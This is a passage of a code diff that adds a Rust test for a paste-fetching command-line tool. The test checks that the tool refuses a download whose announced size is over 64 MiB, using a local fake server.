+    assert_eq!(entries(&user.folder()), ["kept", "tokens"]);
+}
+
+#[test]
+fn get_reads_no_paste_over_64_mib() {
+    if skip("get_reads_no_paste_over_64_mib") {
+        return;
+    }
+    let user = User::new(0);
+    // A server that says how much it sends is refused before the body.
+    let fake = FakeServer::verbatim(
+        format!(
+            "HTTP/1.1 200 Fake\r\nContent-Length: {}\r\nConnection: close\r\n\r\nxyz",
+            (64 << 20) + 1
+        )
+        .into_bytes(),
+    );
+    let o = user.run(&["get", &format!("{}/abcd1234", fake.url())], b"");
+    assert_eq!(o.status.code(), Some(1), "{o:?}");
+    assert!(o.stdout.is_empty(), "{o:?}");
+    let err = text(&o.stderr);
+    let lines: Vec<&str> = err.lines().collect();
+    assert_eq!(lines.len(), 2, "{err:?}");
+    assert!(lines[0].starts_with("curl: (63) "), "{err:?}");
+    assert_eq!(
+        lines[1],
+        format!("scrip: the request to {} failed", fake.url())
+    );
+    assert_eq!(fake.hits(), 1);
+    assert_eq!(entries(&user.folder()), Vec::<String>::new());
 }
